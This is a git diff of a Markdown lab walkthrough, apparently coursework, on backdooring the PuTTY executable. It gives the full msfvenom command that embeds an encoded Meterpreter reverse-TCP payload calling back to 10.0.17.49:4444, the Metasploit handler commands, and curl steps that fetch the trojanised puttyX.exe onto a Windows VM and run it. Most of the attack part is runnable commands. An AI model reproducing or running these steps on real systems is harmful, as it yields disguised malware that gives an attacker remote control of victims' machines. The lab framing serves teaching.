@@ -4,33 +4,20 @@
 
 # 🌲Steps🌲
 
-## 🌹Windows🌹  
+## 🌹Kali🌹  
 ### ⚡1. Download several legitimate Windows executables you would use regularly (e.g., PuTTY, WinSCP, or apps from PortableApps.com)⚡
-* Download PuTTy, save to Desktop, and transfer PuTTy to Kali
-   * https://apps.microsoft.com/detail/xpfnzksklbp7rj?hl=en-US&gl=US 
-<img width="322" height="218" alt="image" src="https://github.com/user-attachments/assets/0db8915c-bb63-458c-856d-ad26b7f05ab5" />
+* PuTTy download
+   * `wget http://the.earth.li/~sgtatham/putty/latest/x86/putty.exe`
 
-***
-<img width="218" height="142" alt="image" src="https://github.com/user-attachments/assets/e267c0a8-c8b2-4b7f-b279-131c012d9166" />
-
-## 🌹Kali🌹 
-### ⚡1.5 Prep the transfer⚡
-* `cd /Desktop`
-* `python3 -m uploadserver 8000`
-<img width="395" height="143" alt="image" src="https://github.com/user-attachments/assets/7bd11368-f350-4eca-9a1f-07dcc8b8b411" />
-
-## 🌹Windows🌹  
-### ⚡1.75 Send PuTTy over⚡
-* `curl.exe -X POST http://10.0.17.49:8080/upload -F "files=@C:\Users\champuser\Desktop\putty.exe"`
-
+<img width="539" height="458" alt="image" src="https://github.com/user-attachments/assets/836849a3-e7f0-469b-802d-2ecfd1ac3b5e" />
 
 ### ⚡ 2. Locate a resource on backdooring EXE files with msfvenom to understand the technique⚡
    * [Backdooring EXE Files](https://www.offsec.com/metasploit-unleashed/backdooring-exe-files/)
 
-## 🌹Kali🌹  
 ### ⚡3. Use msfvenom to embed a Meterpreter payload into the executable⚡
 * Use msfvenom to inject a meterpreter reverse payload into our executable, encode it three times using shikata_ga_nai and save the backdoored file into our webroot directory.
    * `msfvenom -a x86 --platform windows -x putty.exe -k -p windows/meterpreter/reverse_tcp lhost=10.0.17.49 lport=4444 -e x86/shikata_ga_nai -i 3 -b "\x00" -f exe -o puttyX.exe`
+<img width="505" height="218" alt="image" src="https://github.com/user-attachments/assets/5167b84e-9d77-47f5-bcc2-2ed36b6b2bac" />
 
 
 ### ⚡4. Set up your Metasploit listener to receive the connection⚡
@@ -40,10 +27,23 @@
    * msf exploit(handler) > `set LHOST 10.0.17.49`
    * msf exploit(handler) > `set LPORT 4444`
    * msf exploit(handler) > `exploit -j`
+<img width="431" height="212" alt="image" src="https://github.com/user-attachments/assets/242c29ad-cc26-4430-b3ba-6f058faa9fe9" />
+
 
 ## 🌹Windows🌹  
 ### ⚡5. Execute the backdoored program on your Windows 10 VM⚡
-* `.\puttyX.exe`
+* Curl it to your Windows machine:
+   * `curl.exe http://10.0.17.49:8000/puttyX.exe -o puttyX.exe`
+* Execute the backdoored putty:
+   * `.\puttyX.exe`
+<img width="470" height="77" alt="image" src="https://github.com/user-attachments/assets/7cbdfe12-f165-4f92-a96e-db8739d23ab2" />
+
+***
+
+<img width="414" height="73" alt="image" src="https://github.com/user-attachments/assets/8cf4572a-b68b-4c42-8474-0da24c8df0d5" />
+
+***
+<img width="416" height="364" alt="image" src="https://github.com/user-attachments/assets/fb8ea7a6-a8f2-4136-a497-98fd1f43d3f7" />
 
 
 ### ⚡6. Verify that a Meterpreter session is established⚡
